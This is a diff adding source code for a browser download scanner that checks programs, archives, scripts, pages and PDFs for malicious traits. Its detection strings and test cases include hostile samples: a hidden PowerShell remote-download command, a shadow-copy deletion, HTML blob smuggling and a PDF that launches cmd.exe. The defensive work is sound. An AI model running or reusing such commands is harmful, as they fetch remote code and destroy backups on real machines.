@@ -1,0 +1,315 @@
+/// The antivirus. It opens a finished download and reads what is really in it: programs, archives,
+/// documents and scripts. It runs in a thread of its own that sleeps until there is a file, reads a few
+/// megabytes at most of even the largest one, and sends nothing anywhere.
+namespace glasstide.scan
+
+/// What is known about a file before and after it was opened.
+pub struct Found {
+    pub risk: glasstide.threat.Risk = glasstide.threat.Risk {}
+    /// Who signed the program, when Windows confirms the signature.
+    pub signer: str = ""
+    /// `clean`, `bad`, `none` when no antivirus answered, or `gone` when the file is not there any more.
+    pub windows: str = "none"
+}
+
+const PROGRAMS: str = " exe scr com pif msi msix appx bat cmd ps1 vbs vbe js jse wsf hta lnk cpl jar iso img vhd vhdx dll "
+/// Kinds that run as soon as they are opened, and that nobody has a good reason to send alone in an archive.
+const TRAPS: str = " scr pif com vbs vbe jse wsf hta lnk cpl url chm "
+const PAPERS: str = " pdf doc docx xls xlsx ppt pptx rtf txt csv jpg jpeg png gif webp svg mp3 mp4 mov avi mkv zip "
+const SCRIPTS: str = " ps1 psm1 bat cmd vbs vbe js jse wsf hta sh "
+
+pub fn ending(name: str) -> str {
+    let low = std.text.ascii_lower_str(name)
+    let dot = low.rfind(".") ?? low.len()
+    if dot + 1 >= low.len() { "" } else { low[dot + 1..low.len()].clone() }
+}
+
+priv fn one_of(list: str, ext: str) -> bool { !ext.is_empty() && list.contains(" $ext ") }
+priv fn n16(b: [u8], at: u64) -> u64 { if at + 2 > b.len() { 0 } else { b[at].to_u64() + b[at + 1].to_u64() * 256 } }
+priv fn n32(b: [u8], at: u64) -> u64 { n16(b, at) + n16(b, at + 2) * 65536 }
+priv fn is_program(b: [u8]) -> bool { b.len() > 64 && b[0] == 'M' && b[1] == 'Z' }
+
+/// Text for looking things up in: small letters, and without the zero bytes of Windows' wide letters.
+priv fn words_in(b: [u8]) -> str {
+    let zeros: u64 = 0
+    let most = std.num.min(b.len(), 2000)
+    for i in 0..most { if b[i] == 0 { zeros += 1 } }
+    if zeros * 5 < most { return std.text.ascii_lower_str(std.text.from_utf8_lossy(b)) }
+    let out: Vec<u8> = []
+    for x in b { if x != 0 { out.push(x) } }
+    std.text.ascii_lower_str(std.text.from_utf8_lossy(out))
+}
+
+/// What the inside of a file says, whatever it is called. `b` is its beginning, or all of it when it is small.
+pub fn judge_inside(name: str, b: [u8]) -> glasstide.threat.Risk {
+    let r = glasstide.threat.Risk {}
+    let ext = ending(name)
+    let start = words_in(b[0..std.num.min(b.len(), 400)])
+    // The harmless file every antivirus answers to, so that people can see theirs work.
+    if start.starts_with("x5o!p%@ap") && start.contains("eicar-standard-antivirus") { r.add(100, "It is the standard test virus. It is harmless, and I am meant to catch it."); return r }
+    let link = b.len() > 76 && n32(b, 0) == 0x4C && n32(b, 4) == 0x00021401
+    if link || one_of(SCRIPTS, ext) {
+        let t = words_in(b)
+        let hides = t.contains("-w hidden") || t.contains("-windowstyle hidden") || t.contains("-w h ")
+        let coded = t.contains("-enc ") || t.contains("-encodedcommand") || t.contains("frombase64string") || t.contains("certutil -decode")
+        let gets = t.contains("http://") || t.contains("https://") || t.contains("downloadstring") || t.contains("downloadfile")
+        let runs = t.contains("| iex") || t.contains("|iex") || t.contains("iex(") || t.contains("iex (") || t.contains("invoke-expression")
+        if t.contains("mppreference") && (t.contains("-exclusion") || t.contains("realtimemonitoring")) { r.add(85, "It turns off the virus protection in Windows.") }
+        if t.contains("delete shadows") || t.contains("delete catalog") { r.add(85, "It deletes this computer's backups, which is what ransomware does first.") }
+        if (hides && (gets || coded)) || (coded && runs) { r.add(75, "It secretly runs hidden commands.") }
+        if link && r.score < glasstide.threat.STOP && (t.contains("powershell") || t.contains("mshta") || t.contains("cmd.exe") || t.contains("wscript") || t.contains("rundll32")) { r.add(75, "It looks like a file, but it is a shortcut that runs a command.") }
+    }
+    if start.trim().starts_with("<") && (one_of(" html htm xhtml shtml svg xht ", ext) || one_of(PAPERS, ext)) {
+        let t = words_in(b)
+        // A page that carries a program in pieces and puts it together once it is opened.
+        if (t.contains("createobjecturl") || t.contains("mssaveoropenblob")) && t.contains("atob(") && (t.contains(".click(") || t.contains("mssaveoropenblob")) { r.add(75, "It is a web page that builds a hidden file and hands it to you.") }
+        else if t.contains("type=\"password\"") || t.contains("type=password") || t.contains("type='password'") { r.add(45, "It is a web page saved as a file that asks for a password. Real sign-in pages do not come as files.") }
+    }
+    if b.len() > 4 && start.starts_with("%pdf") {
+        let t = std.text.from_utf8_lossy(b)
+        if t.contains("/Launch") && (t.contains("/Win") || t.contains("/F")) && (t.contains("cmd") || t.contains("powershell") || t.contains(".exe")) { r.add(80, "It is a PDF that tries to start a program.") }
+    }
+    r
+}
+
+/// One file in an archive.
+pub struct Entry { pub name: str, pub locked: bool, pub packed: u64, pub full: u64, pub method: u64, pub at: u64 }
+
+/// Where the list of files in a ZIP is, from the last bytes of it: position and length.
+pub fn zip_list(tail: [u8]) -> Option<(u64, u64)> {
+    if tail.len() < 22 { return .None }
+    let i = tail.len() - 21
+    while i > 0 {
+        i -= 1
+        if tail[i] == 'P' && tail[i + 1] == 'K' && tail[i + 2] == 5 && tail[i + 3] == 6 { return .Some((n32(tail, i + 16), n32(tail, i + 12))) }
+    }
+    .None
+}
+
+pub fn zip_entries(d: [u8]) -> Vec<Entry> {
+    let out: Vec<Entry> = []
+    let i: u64 = 0
+    while i + 46 <= d.len() && d[i] == 'P' && d[i + 1] == 'K' && d[i + 2] == 1 && d[i + 3] == 2 && out.len() < 20000 {
+        let n = n16(d, i + 28)
+        if i + 46 + n > d.len() { break }
+        out.push(Entry { name: std.text.from_utf8_lossy(d[i + 46..i + 46 + n]), locked: n16(d, i + 8) % 2 == 1, method: n16(d, i + 10), packed: n32(d, i + 20), full: n32(d, i + 24), at: n32(d, i + 42) })
+        i += 46 + n + n16(d, i + 30) + n16(d, i + 32)
+    }
+    out
+}
+
+priv fn last(path: str) -> str { let p = path.replace("\\", "/").split("/"); p[p.len() - 1].clone() }
+
+/// What the names in an archive give away. `ext` is the archive's own ending.
+pub fn judge_names(ext: str, all: [Entry]) -> glasstide.threat.Risk {
+    let r = glasstide.threat.Risk {}
+    let files: u64 = 0
+    let programs: u64 = 0
+    let locked = false
+    let macros = false
+    let packed: u64 = 0
+    let full: u64 = 0
+    for e in all { if !e.name.ends_with("/") { files += 1 } }
+    for e in all {
+        if e.name.ends_with("/") { continue }
+        let name = last(e.name)
+        let kind = ending(name)
+        packed += e.packed
+        full += e.full
+        if e.locked { locked = true }
+        if name == "vbaProject.bin" { macros = true }
+        if e.name.replace("\\", "/").starts_with("../") || e.name.replace("\\", "/").contains("/../") { if r.score < 75 { r.add(75, "It tries to put files outside the folder you unpack it in.") } }
+        if name.contains("\u{202E}") || name.contains("\u{2066}") || name.contains("\u{2067}") { if r.score < 85 { r.add(85, "A file in it has hidden characters that reverse how its name reads.") } }
+        if one_of(PROGRAMS, kind) {
+            programs += 1
+            let stem = name[0..name.len() - kind.len() - 1].trim()
+            let shown = ending(stem)
+            if one_of(PAPERS, shown) && kind != "js" && kind != "dll" && kind != "jar" && r.score < 85 { r.add(85, "\"$name\" in it pretends to be a .$shown file, but it is a .$kind program.") }
+        }
+        if files <= 5 && one_of(TRAPS, kind) && r.score < 70 { r.add(70, "\"$name\" in it runs as soon as it is opened. Hardly anyone sends that for a good reason.") }
+        if files <= 2 && kind == "js" && ext == "zip" && r.score < 60 { r.add(60, "All it holds is a script. Opening \"$name\" in Windows runs it.") }
+    }
+    if macros && one_of(" docx xlsx pptx dotx xltx potx ", ext) { r.add(85, "Its name says it has no macros, but it does.") }
+    if ext == "zip" || ext == "" {
+        if locked && programs > 0 { r.add(50, "It holds a program behind a password, so no virus scanner can look at it.") }
+        else if programs > 0 && files <= 40 && r.score == 0 { r.add(20, "It holds a program.") }
+        // 42 kilobytes that unpack to fill a disk.
+        if full > 20_000_000_000 && packed > 0 && full / packed > 500 { r.add(75, "It would unpack to something enormous and fill your disk.") }
+    }
+    r
+}
+
+/// Scrambled bytes are all equally common. Program code never is, unless it was packed to hide it.
+pub fn scrambled(b: [u8]) -> bool {
+    if b.len() < 8192 { return false }
+    let seen: Vec<u64> = Vec.filled<u64>(256, 0)
+    for x in b { seen[x.to_u64()] += 1 }
+    let sum: u64 = 0
+    for c in seen { sum += c * c }
+    sum * 256 * 100 < b.len() * b.len() * 118
+}
+
+/// The first part of a Windows program that holds code: position and length.
+pub fn code_of(b: [u8]) -> Option<(u64, u64)> {
+    if !is_program(b) { return .None }
+    let pe = n32(b, 60)
+    if pe + 24 > b.len() || b[pe] != 'P' || b[pe + 1] != 'E' { return .None }
+    let at = pe + 24 + n16(b, pe + 20)
+    for i in 0..std.num.min(n16(b, pe + 6), 96) {
+        let s = at + i * 40
+        if s + 40 > b.len() { break }
+        // Marked as something that runs.
+        if n32(b, s + 36) / 0x20000000 % 2 == 1 && n32(b, s + 16) > 0 { return .Some((n32(b, s + 20), n32(b, s + 16))) }
+    }
+    .None
+}
+
+priv fn piece(fd: std.os.Fd, at: u64, most: u64) -> Vec<u8> needs { std.sys.Fs } {
+    let out = std.bytes.Bytes.new()
+    try {
+        while out.len() < most {
+            let n = std.sys.Fs.read_at(fd, at + out.len(), most - out.len(), mut out)?
+            if n == 0 { break }
+        }
+    } catch { std.sys.IoError { .. } => {} }
+    out.into_vec()
+}
+
+/// The beginning of a file in an archive, unpacked.
+priv fn taste(fd: std.os.Fd, e: Entry) -> Vec<u8> needs { std.sys.Fs } {
+    let h = piece(fd, e.at, 30)
+    if e.locked || h.len() < 30 || h[0] != 'P' || h[1] != 'K' { return [] }
+    let raw = piece(fd, e.at + 30 + n16(h, 26) + n16(h, 28), std.num.min(e.packed, 131072))
+    if e.method == 0 { return raw }
+    if e.method != 8 { return [] }
+    let out: Vec<u8> = []
+    let _ = try std.compress.deflate.inflate_prefix_into(raw, std.compress.deflate.Options { max_out: 131072 }, 32768, mut out)
+    out
+}
+
+priv fn worst(mut r: glasstide.threat.Risk, more: glasstide.threat.Risk, before: str) {
+    if more.score == 0 { return }
+    // Small remarks say nothing next to a real finding.
+    if (more.score >= glasstide.threat.CAUTION && r.score < glasstide.threat.CAUTION) || (more.score >= glasstide.threat.STOP && r.score < glasstide.threat.STOP) { r.reasons = [] }
+    if (more.score < glasstide.threat.CAUTION && r.score > 0) || (more.score < glasstide.threat.STOP && r.score >= glasstide.threat.STOP) { return }
+    r.score = std.num.max(r.score, more.score)
+    for w in more.reasons { if !r.reasons.contains("$before$w") { r.reasons.push("$before$w") } }
+}
+
+/// Opens the file and weighs everything together. `made` is true when the page built the file itself.
+/// `told` is what Windows says about it, see `platform.h`.
+pub fn examine(path: str, name: str, source: str, made: bool, told: str) -> Found needs { std.sys.Fs } {
+    let f = Found {}
+    if !(std.sys.Fs.exists(path) ?? false) { f.windows = "gone"; return f }
+    let sign = ""
+    for line in told.lines() {
+        if line.starts_with("virus=") { f.windows = line[6..line.len()].clone() }
+        if line.starts_with("sign=") { sign = line[5..line.len()].clone() }
+        if line.starts_with("by=") { f.signer = line[3..line.len()].clone() }
+    }
+    let r = glasstide.threat.Risk {}
+    let ext = ending(name)
+    let size: u64 = 0
+    let head: Vec<u8> = []
+    try {
+        let fd = std.sys.Fs.open(path, .Read)?
+        defer std.sys.Fs.close_quiet(move fd)
+        size = std.sys.Fs.size(fd)?
+        head = piece(fd, 0, 65536)
+        r = glasstide.threat.judge_file(name, head[0..std.num.min(head.len(), 512)], source)
+        // Pages, papers and scripts are read whole, up to a size none of them needs.
+        let whole = head.clone()
+        if size > 65536 && !is_program(head) && (one_of(SCRIPTS, ext) || one_of(" html htm xhtml shtml svg pdf ", ext)) { whole = piece(fd, 0, 4194304) }
+        worst(mut r, judge_inside(name, whole), "")
+        if head.len() > 3 && head[0] == 'P' && head[1] == 'K' {
+            let from = size - std.num.min(size, 66000)
+            if zip_list(piece(fd, from, 66000)) is .Some(at) {
+                let all = zip_entries(piece(fd, at.0, std.num.min(at.1, 4194304)))
+                worst(mut r, judge_names(ext, all), "")
+                // Then look into the files themselves. In a big archive only those most likely to matter.
+                let looked: u64 = 0
+                let few = all.len() <= 12
+                for e in all {
+                    if looked >= 40 || ext == "jar" || ext == "apk" { break }
+                    let kind = ending(e.name)
+                    if e.name.ends_with("/") || !(few || one_of(PAPERS, kind) || kind == "com") { continue }
+                    looked += 1
+                    let b = taste(fd, e)
+                    let inner = last(e.name)
+                    if is_program(b) && one_of(PAPERS, kind) { worst(mut r, glasstide.threat.Risk { score: 90, reasons: ["\"$inner\" in it is really a program, although its name says .$kind."] }, "") }
+                    let deep = judge_inside(inner, b)
+                    if deep.score >= glasstide.threat.STOP { worst(mut r, deep, "Inside it, \"$inner\": ") }
+                }
+            }
+        }
+        if is_program(head) {
+            if code_of(head) is .Some(at) {
+                let hidden = scrambled(piece(fd, at.0, std.num.min(at.1, 65536)))
+                if hidden && sign != "ok" { r.add(25, "Its code is scrambled so that nobody can read what it does.") }
+            }
+        }
+    } catch { std.sys.IoError { .. } => {} }
+    if sign == "altered" { worst(mut r, glasstide.threat.Risk { score: 90, reasons: ["Someone changed this program after its maker signed it."] }, "") }
+    if sign == "refused" { worst(mut r, glasstide.threat.Risk { score: 80, reasons: ["Windows does not trust the signature on it."] }, "") }
+    if sign == "none" && is_program(head) { r.add(5, "Nobody signed it, so nobody vouches for where it comes from.") }
+    if sign == "ok" && r.score == 20 && r.reasons.len() == 1 { r.score = 0; r.reasons = [] }
+    if size > 0 && size < 20_000_000 && one_of(" iso img vhd vhdx ", ext) { r.add(30, "Small disk images are a common way to slip a program past the warnings in Windows.") }
+    if made && r.score >= 20 && sign != "ok" { r.add(25, "The page put this file together here on your computer, which hides it from checks on the way.") }
+    if f.windows == "bad" { worst(mut r, glasstide.threat.Risk { score: 100, reasons: ["Your computer's antivirus knows it as malware."] }, "") }
+    f.risk = move r
+    f
+}
+
+/// Takes files from the queue until the browser quits.
+pub fn work() needs { std.sys.Fs, glasstide.bridge.Host } {
+    while glasstide.bridge.next_file(600000) is .Some(m) {
+        // The file, its name, where it came from, whether the page made it, whether to ask Windows.
+        if m.len() < 6 { continue }
+        let told = if m[5] == "1" { glasstide.bridge.opinion(m[1]) } else { "" }
+        let f = examine(m[1], m[2], m[3], m[4] == "1", told)
+        glasstide.bridge.send(["tell", "scanned", m[1].clone(), "${f.risk.score}", std.json.encode(f.risk.reasons), f.signer.clone(), f.windows.clone()])
+    }
+}
+
+priv fn listed(name: str) -> Entry { Entry { name: name.clone(), locked: false, packed: 10, full: 10, method: 8, at: 0 } }
+
+test "names inside archives" {
+    assert judge_names("zip", [listed("photo.jpg"), listed("notes.txt")]).score == 0
+    assert judge_names("zip", [listed("app/setup.exe"), listed("app/readme.txt")]).score == 20
+    assert judge_names("zip", [listed("invoice.pdf.exe")]).score >= glasstide.threat.STOP
+    assert judge_names("zip", [listed("invoice.pdf          .exe")]).score >= glasstide.threat.STOP
+    assert judge_names("zip", [listed("scan_0231.lnk")]).score >= glasstide.threat.STOP
+    assert judge_names("zip", [listed("../../start/run.bat")]).score >= glasstide.threat.STOP
+    assert judge_names("docx", [listed("word/document.xml"), listed("word/vbaProject.bin")]).score >= glasstide.threat.STOP
+    assert judge_names("docm", [listed("word/vbaProject.bin")]).score == 0
+    let shut = listed("setup.exe")
+    shut.locked = true
+    let r = judge_names("zip", [shut])
+    assert r.score >= glasstide.threat.CAUTION && r.score < glasstide.threat.STOP
+    // Source code is full of scripts.
+    let code: Vec<Entry> = []
+    for i in 0..60 { code.push(listed("src/tool$i.js")); code.push(listed("src/run$i.vbs")) }
+    assert judge_names("zip", code).score < glasstide.threat.CAUTION
+}
+
+test "what scripts and pages do" {
+    let bad = glasstide.threat.STOP
+    assert judge_inside("a.ps1", b"powershell -w hidden -c (New-Object Net.WebClient).DownloadString('https://x.top/a')").score >= bad
+    assert judge_inside("a.bat", b"vssadmin Delete Shadows /all /quiet").score >= bad
+    assert judge_inside("install.ps1", b"Invoke-WebRequest https://example.com/tool.zip -OutFile tool.zip\nExpand-Archive tool.zip").score == 0
+    assert judge_inside("build.sh", b"#!/bin/sh\nset -e\nmake all\n").score == 0
+    assert judge_inside("doc.html", b"<html><script>const b=new Blob([atob(d)]);a.href=URL.createObjectURL(b);a.click()</script>").score >= bad
+    assert judge_inside("saved.html", b"<!doctype html><title>News</title><p>Words</p>").score == 0
+    assert judge_inside("a.pdf", b"%PDF-1.7 << /S /Launch /Win << /F (cmd.exe) >> >>").score >= bad
+    assert judge_inside("a.pdf", b"%PDF-1.7 << /Type /Catalog >>").score == 0
+}
+
+test "packed code" {
+    let even: Vec<u8> = []
+    let x: u64 = 12345
+    for _ in 0..40000 { x = (x * 1103515245 + 12345) % 2147483648; even.push((x / 65536 % 256).to_u8()) }
+    assert scrambled(even)
+    let code: Vec<u8> = []
+    for i in 0..40000u64 { code.push(if i % 3 == 0 { 0u8 } else { even[i] }) }
+    assert !scrambled(code)
+}
